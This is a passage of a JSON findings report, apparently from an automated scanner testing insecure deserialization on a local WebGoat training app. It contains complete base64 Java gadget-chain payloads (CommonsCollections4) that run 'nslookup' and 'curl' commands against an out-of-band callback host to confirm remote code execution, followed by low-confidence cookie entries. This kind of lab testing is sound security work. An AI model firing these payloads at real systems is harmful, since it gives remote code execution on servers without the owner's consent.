eHEAfgANeA==",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "CommonsCollections4",
+          "command": "nslookup 8afc6083b5b1.oob.ethicquocthesis.id.vn",
+          "function": null,
+          "payload": "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7eHAAAAACc3IAQm9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuY29tcGFyYXRvcnMuVHJhbnNmb3JtaW5nQ29tcGFyYXRvci/5hPArsQjMAgACTAAJZGVjb3JhdGVkcQB+AAFMAAt0cmFuc2Zvcm1lcnQALUxvcmcvYXBhY2hlL2NvbW1vbnMvY29sbGVjdGlvbnM0L1RyYW5zZm9ybWVyO3hwc3IAQG9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuY29tcGFyYXRvcnMuQ29tcGFyYWJsZUNvbXBhcmF0b3L79JkluG6xNwIAAHhwc3IAO29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuZnVuY3RvcnMuQ2hhaW5lZFRyYW5zZm9ybWVyMMeX7Ch6lwQCAAFbAA1pVHJhbnNmb3JtZXJzdAAuW0xvcmcvYXBhY2hlL2NvbW1vbnMvY29sbGVjdGlvbnM0L1RyYW5zZm9ybWVyO3hwdXIALltMb3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zNC5UcmFuc2Zvcm1lcjs5gTr7CNo/pQIAAHhwAAAAAnNyADxvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnM0LmZ1bmN0b3JzLkNvbnN0YW50VHJhbnNmb3JtZXJYdpARQQKxlAIAAUwACWlDb25zdGFudHQAEkxqYXZhL2xhbmcvT2JqZWN0O3hwdnIAN2NvbS5zdW4ub3JnLmFwYWNoZS54YWxhbi5pbnRlcm5hbC54c2x0Yy50cmF4LlRyQVhGaWx0ZXIAAAAAAAAAAAAAAHhwc3IAP29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuZnVuY3RvcnMuSW5zdGFudGlhdGVUcmFuc2Zvcm1lcjSL9H+khtA7AgACWwAFaUFyZ3N0ABNbTGphdmEvbGFuZy9PYmplY3Q7WwALaVBhcmFtVHlwZXN0ABJbTGphdmEvbGFuZy9DbGFzczt4cHVyABNbTGphdmEubGFuZy5PYmplY3Q7kM5YnxBzKWwCAAB4cAAAAAFzcgA6Y29tLnN1bi5vcmcuYXBhY2hlLnhhbGFuLmludGVybmFsLnhzbHRjLnRyYXguVGVtcGxhdGVzSW1wbAlXT8FurKszAwAGSQANX2luZGVudE51bWJlckkADl90cmFuc2xldEluZGV4WwAKX2J5dGVjb2Rlc3QAA1tbQlsABl9jbGFzc3EAfgAUTAAFX25hbWV0ABJMamF2YS9sYW5nL1N0cmluZztMABFfb3V0cHV0UHJvcGVydGllc3QAFkxqYXZhL3V0aWwvUHJvcGVydGllczt4cAAAAAD/////dXIAA1tbQkv9GRVnZ9s3AgAAeHAAAAACdXIAAltCrPMX+AYIVOACAAB4cAAABsHK/rq+AAAAMgA5CgADACIHADcHACUHACYBABBzZXJpYWxWZXJzaW9uVUlEAQABSgEADUNvbnN0YW50VmFsdWUFrSCT85Hd7z4BAAY8aW5pdD4BAAMoKVYBAARDb2RlAQAPTGluZU51bWJlclRhYmxlAQASTG9jYWxWYXJpYWJsZVRhYmxlAQAEdGhpcwEAE1N0dWJUcmFuc2xldFBheWxvYWQBAAxJbm5lckNsYXNzZXMBADVMeXNvc2VyaWFsL3BheWxvYWRzL3V0aWwvR2FkZ2V0cyRTdHViVHJhbnNsZXRQYXlsb2FkOwEACXRyYW5zZm9ybQEAcihMY29tL3N1bi9vcmcvYXBhY2hlL3hhbGFuL2ludGVybmFsL3hzbHRjL0RPTTtbTGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjspVgEACGRvY3VtZW50AQAtTGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ET007AQAIaGFuZGxlcnMBAEJbTGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjsBAApFeGNlcHRpb25zBwAnAQCmKExjb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvRE9NO0xjb20vc3VuL29yZy9hcGFjaGUveG1sL2ludGVybmFsL2R0bS9EVE1BeGlzSXRlcmF0b3I7TGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjspVgEACGl0ZXJhdG9yAQA1TGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvZHRtL0RUTUF4aXNJdGVyYXRvcjsBAAdoYW5kbGVyAQBBTGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjsBAApTb3VyY2VGaWxlAQAMR2FkZ2V0cy5qYXZhDAAKAAsHACgBADN5c29zZXJpYWwvcGF5bG9hZHMvdXRpbC9HYWRnZXRzJFN0dWJUcmFuc2xldFBheWxvYWQBAEBjb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvcnVudGltZS9BYnN0cmFjdFRyYW5zbGV0AQAUamF2YS9pby9TZXJpYWxpemFibGUBADljb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvVHJhbnNsZXRFeGNlcHRpb24BAB95c29zZXJpYWwvcGF5bG9hZHMvdXRpbC9HYWRnZXRzAQAIPGNsaW5pdD4BABFqYXZhL2xhbmcvUnVudGltZQcAKgEACmdldFJ1bnRpbWUBABUoKUxqYXZhL2xhbmcvUnVudGltZTsMACwALQoAKwAuAQAvbnNsb29rdXAgOGFmYzYwODNiNWIxLm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4IADABAARleGVjAQAnKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS9sYW5nL1Byb2Nlc3M7DAAyADMKACsANAEADVN0YWNrTWFwVGFibGUBABx5c29zZXJpYWwvUHduZXIyNDU4MjU2MjI5Njg2AQAeTHlzb3NlcmlhbC9Qd25lcjI0NTgyNTYyMjk2ODY7ACEAAgADAAEABAABABoABQAGAAEABwAAAAIACAAEAAEACgALAAEADAAAAC8AAQABAAAABSq3AAGxAAAAAgANAAAABgABAAAALwAOAAAADAABAAAABQAPADgAAAABABMAFAACAAwAAAA/AAAAAwAAAAGxAAAAAgANAAAABgABAAAANAAOAAAAIAADAAAAAQAPADgAAAAAAAEAFQAWAAEAAAABABcAGAACABkAAAAEAAEAGgABABMAGwACAAwAAABJAAAABAAAAAGxAAAAAgANAAAABgABAAAAOAAOAAAAKgAEAAAAAQAPADgAAAAAAAEAFQAWAAEAAAABABwAHQACAAAAAQAeAB8AAwAZAAAABAABABoACAApAAsAAQAMAAAAJAADAAIAAAAPpwADAUy4AC8SMbYANVexAAAAAQA2AAAAAwABAwACACAAAAACACEAEQAAAAoAAQACACMAEAAJdXEAfgAfAAAB1Mr+ur4AAAAyABsKAAMAFQcAFwcAGAcAGQEAEHNlcmlhbFZlcnNpb25VSUQBAAFKAQANQ29uc3RhbnRWYWx1ZQVx5mnuPG1HGAEABjxpbml0PgEAAygpVgEABENvZGUBAA9MaW5lTnVtYmVyVGFibGUBABJMb2NhbFZhcmlhYmxlVGFibGUBAAR0aGlzAQADRm9vAQAMSW5uZXJDbGFzc2VzAQAlTHlzb3NlcmlhbC9wYXlsb2Fkcy91dGlsL0dhZGdldHMkRm9vOwEAClNvdXJjZUZpbGUBAAxHYWRnZXRzLmphdmEMAAoACwcAGgEAI3lzb3NlcmlhbC9wYXlsb2Fkcy91dGlsL0dhZGdldHMkRm9vAQAQamF2YS9sYW5nL09iamVjdAEAFGphdmEvaW8vU2VyaWFsaXphYmxlAQAfeXNvc2VyaWFsL3BheWxvYWRzL3V0aWwvR2FkZ2V0cwAhAAIAAwABAAQAAQAaAAUABgABAAcAAAACAAgAAQABAAoACwABAAwAAAAvAAEAAQAAAAUqtwABsQAAAAIADQAAAAYAAQAAADwADgAAAAwAAQAAAAUADwASAAAAAgATAAAAAgAUABEAAAAKAAEAAgAWABAACXB0AARQd25ycHcBAHh1cgASW0xqYXZhLmxhbmcuQ2xhc3M7qxbXrsvNWpkCAAB4cAAAAAF2cgAdamF2YXgueG1sLnRyYW5zZm9ybS5UZW1wbGF0ZXMAAAAAAAAAAAAAAHhwdwQAAAADc3IAEWphdmEubGFuZy5JbnRlZ2VyEuKgpPeBhzgCAAFJAAV2YWx1ZXhyABBqYXZhLmxhbmcuTnVtYmVyhqyVHQuU4IsCAAB4cAAAAAFxAH4AKXg=",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        },
+        {
+          "payload_type": "java_rce_escalation",
+          "chain": "CommonsCollections4",
+          "command": "curl http://8afc6083b5b1.oob.ethicquocthesis.id.vn/cc-rce-confirmed",
+          "function": null,
+          "payload": "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7eHAAAAACc3IAQm9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuY29tcGFyYXRvcnMuVHJhbnNmb3JtaW5nQ29tcGFyYXRvci/5hPArsQjMAgACTAAJZGVjb3JhdGVkcQB+AAFMAAt0cmFuc2Zvcm1lcnQALUxvcmcvYXBhY2hlL2NvbW1vbnMvY29sbGVjdGlvbnM0L1RyYW5zZm9ybWVyO3hwc3IAQG9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuY29tcGFyYXRvcnMuQ29tcGFyYWJsZUNvbXBhcmF0b3L79JkluG6xNwIAAHhwc3IAO29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuZnVuY3RvcnMuQ2hhaW5lZFRyYW5zZm9ybWVyMMeX7Ch6lwQCAAFbAA1pVHJhbnNmb3JtZXJzdAAuW0xvcmcvYXBhY2hlL2NvbW1vbnMvY29sbGVjdGlvbnM0L1RyYW5zZm9ybWVyO3hwdXIALltMb3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zNC5UcmFuc2Zvcm1lcjs5gTr7CNo/pQIAAHhwAAAAAnNyADxvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnM0LmZ1bmN0b3JzLkNvbnN0YW50VHJhbnNmb3JtZXJYdpARQQKxlAIAAUwACWlDb25zdGFudHQAEkxqYXZhL2xhbmcvT2JqZWN0O3hwdnIAN2NvbS5zdW4ub3JnLmFwYWNoZS54YWxhbi5pbnRlcm5hbC54c2x0Yy50cmF4LlRyQVhGaWx0ZXIAAAAAAAAAAAAAAHhwc3IAP29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9uczQuZnVuY3RvcnMuSW5zdGFudGlhdGVUcmFuc2Zvcm1lcjSL9H+khtA7AgACWwAFaUFyZ3N0ABNbTGphdmEvbGFuZy9PYmplY3Q7WwALaVBhcmFtVHlwZXN0ABJbTGphdmEvbGFuZy9DbGFzczt4cHVyABNbTGphdmEubGFuZy5PYmplY3Q7kM5YnxBzKWwCAAB4cAAAAAFzcgA6Y29tLnN1bi5vcmcuYXBhY2hlLnhhbGFuLmludGVybmFsLnhzbHRjLnRyYXguVGVtcGxhdGVzSW1wbAlXT8FurKszAwAGSQANX2luZGVudE51bWJlckkADl90cmFuc2xldEluZGV4WwAKX2J5dGVjb2Rlc3QAA1tbQlsABl9jbGFzc3EAfgAUTAAFX25hbWV0ABJMamF2YS9sYW5nL1N0cmluZztMABFfb3V0cHV0UHJvcGVydGllc3QAFkxqYXZhL3V0aWwvUHJvcGVydGllczt4cAAAAAD/////dXIAA1tbQkv9GRVnZ9s3AgAAeHAAAAACdXIAAltCrPMX+AYIVOACAAB4cAAABtXK/rq+AAAAMgA5CgADACIHADcHACUHACYBABBzZXJpYWxWZXJzaW9uVUlEAQABSgEADUNvbnN0YW50VmFsdWUFrSCT85Hd7z4BAAY8aW5pdD4BAAMoKVYBAARDb2RlAQAPTGluZU51bWJlclRhYmxlAQASTG9jYWxWYXJpYWJsZVRhYmxlAQAEdGhpcwEAE1N0dWJUcmFuc2xldFBheWxvYWQBAAxJbm5lckNsYXNzZXMBADVMeXNvc2VyaWFsL3BheWxvYWRzL3V0aWwvR2FkZ2V0cyRTdHViVHJhbnNsZXRQYXlsb2FkOwEACXRyYW5zZm9ybQEAcihMY29tL3N1bi9vcmcvYXBhY2hlL3hhbGFuL2ludGVybmFsL3hzbHRjL0RPTTtbTGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjspVgEACGRvY3VtZW50AQAtTGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ET007AQAIaGFuZGxlcnMBAEJbTGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjsBAApFeGNlcHRpb25zBwAnAQCmKExjb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvRE9NO0xjb20vc3VuL29yZy9hcGFjaGUveG1sL2ludGVybmFsL2R0bS9EVE1BeGlzSXRlcmF0b3I7TGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjspVgEACGl0ZXJhdG9yAQA1TGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvZHRtL0RUTUF4aXNJdGVyYXRvcjsBAAdoYW5kbGVyAQBBTGNvbS9zdW4vb3JnL2FwYWNoZS94bWwvaW50ZXJuYWwvc2VyaWFsaXplci9TZXJpYWxpemF0aW9uSGFuZGxlcjsBAApTb3VyY2VGaWxlAQAMR2FkZ2V0cy5qYXZhDAAKAAsHACgBADN5c29zZXJpYWwvcGF5bG9hZHMvdXRpbC9HYWRnZXRzJFN0dWJUcmFuc2xldFBheWxvYWQBAEBjb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvcnVudGltZS9BYnN0cmFjdFRyYW5zbGV0AQAUamF2YS9pby9TZXJpYWxpemFibGUBADljb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvVHJhbnNsZXRFeGNlcHRpb24BAB95c29zZXJpYWwvcGF5bG9hZHMvdXRpbC9HYWRnZXRzAQAIPGNsaW5pdD4BABFqYXZhL2xhbmcvUnVudGltZQcAKgEACmdldFJ1bnRpbWUBABUoKUxqYXZhL2xhbmcvUnVudGltZTsMACwALQoAKwAuAQBDY3VybCBodHRwOi8vOGFmYzYwODNiNWIxLm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4vY2MtcmNlLWNvbmZpcm1lZAgAMAEABGV4ZWMBACcoTGphdmEvbGFuZy9TdHJpbmc7KUxqYXZhL2xhbmcvUHJvY2VzczsMADIAMwoAKwA0AQANU3RhY2tNYXBUYWJsZQEAHHlzb3NlcmlhbC9Qd25lcjI0NTg2NDEyMDU4NDkBAB5MeXNvc2VyaWFsL1B3bmVyMjQ1ODY0MTIwNTg0OTsAIQACAAMAAQAEAAEAGgAFAAYAAQAHAAAAAgAIAAQAAQAKAAsAAQAMAAAALwABAAEAAAAFKrcAAbEAAAACAA0AAAAGAAEAAAAvAA4AAAAMAAEAAAAFAA8AOAAAAAEAEwAUAAIADAAAAD8AAAADAAAAAbEAAAACAA0AAAAGAAEAAAA0AA4AAAAgAAMAAAABAA8AOAAAAAAAAQAVABYAAQAAAAEAFwAYAAIAGQAAAAQAAQAaAAEAEwAbAAIADAAAAEkAAAAEAAAAAbEAAAACAA0AAAAGAAEAAAA4AA4AAAAqAAQAAAABAA8AOAAAAAAAAQAVABYAAQAAAAEAHAAdAAIAAAABAB4AHwADABkAAAAEAAEAGgAIACkACwABAAwAAAAkAAMAAgAAAA+nAAMBTLgALxIxtgA1V7EAAAABADYAAAADAAEDAAIAIAAAAAIAIQARAAAACgABAAIAIwAQAAl1cQB+AB8AAAHUyv66vgAAADIAGwoAAwAVBwAXBwAYBwAZAQAQc2VyaWFsVmVyc2lvblVJRAEAAUoBAA1Db25zdGFudFZhbHVlBXHmae48bUcYAQAGPGluaXQ+AQADKClWAQAEQ29kZQEAD0xpbmVOdW1iZXJUYWJsZQEAEkxvY2FsVmFyaWFibGVUYWJsZQEABHRoaXMBAANGb28BAAxJbm5lckNsYXNzZXMBACVMeXNvc2VyaWFsL3BheWxvYWRzL3V0aWwvR2FkZ2V0cyRGb287AQAKU291cmNlRmlsZQEADEdhZGdldHMuamF2YQwACgALBwAaAQAjeXNvc2VyaWFsL3BheWxvYWRzL3V0aWwvR2FkZ2V0cyRGb28BABBqYXZhL2xhbmcvT2JqZWN0AQAUamF2YS9pby9TZXJpYWxpemFibGUBAB95c29zZXJpYWwvcGF5bG9hZHMvdXRpbC9HYWRnZXRzACEAAgADAAEABAABABoABQAGAAEABwAAAAIACAABAAEACgALAAEADAAAAC8AAQABAAAABSq3AAGxAAAAAgANAAAABgABAAAAPAAOAAAADAABAAAABQAPABIAAAACABMAAAACABQAEQAAAAoAAQACABYAEAAJcHQABFB3bnJwdwEAeHVyABJbTGphdmEubGFuZy5DbGFzczurFteuy81amQIAAHhwAAAAAXZyAB1qYXZheC54bWwudHJhbnNmb3JtLlRlbXBsYXRlcwAAAAAAAAAAAAAAeHB3BAAAAANzcgARamF2YS5sYW5nLkludGVnZXIS4qCk94GHOAIAAUkABXZhbHVleHIAEGphdmEubGFuZy5OdW1iZXKGrJUdC5TgiwIAAHhwAAAAAXEAfgApeA==",
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "signal": "weak",
+          "indicators": [
+            "Observation: response length changed by -27 bytes (baseline=311 mutated=284, same status 200) — possible behavioral change, verify manually"
+          ],
+          "baseline": {
+            "status": 200,
+            "length": 311,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"That is not the VulnerableTaskHolder object. However a plain String is harmless. Let's try again with the right object.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          },
+          "mutated": {
+            "status": 200,
+            "length": 284,
+            "body_sample": "{\n  \"assignment\" : \"InsecureDeserializationTask\",\n  \"attemptWasMade\" : true,\n  \"feedback\" : \"The serialization id does not match. Probably the version has been updated. Let's try again.\",\n  \"feedbackArgs\" : null,\n  \"lessonCompleted\" : false,\n  \"output\" : null,\n  \"outputArgs\" : null\n}"
+          }
+        }
+      ],
+      "oob_confirmed": true
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/register.mvc",
+      "method": "POST",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 3,
+      "oob_token": "0d4f1c0122de",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/mail/count",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 5,
+      "oob_token": "7e3caa2ba2a6",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/js/goatApp/templates/paging_controls.html",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "24321aeff738",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/labels.mvc",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "c38940ff4d47",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/lessonmenu.mvc",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 6,
+      "oob_token": "64b5a71eb9eb",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/WebGoatIntroduction.lesson.lesson",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "8beaf6d5e1a0",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
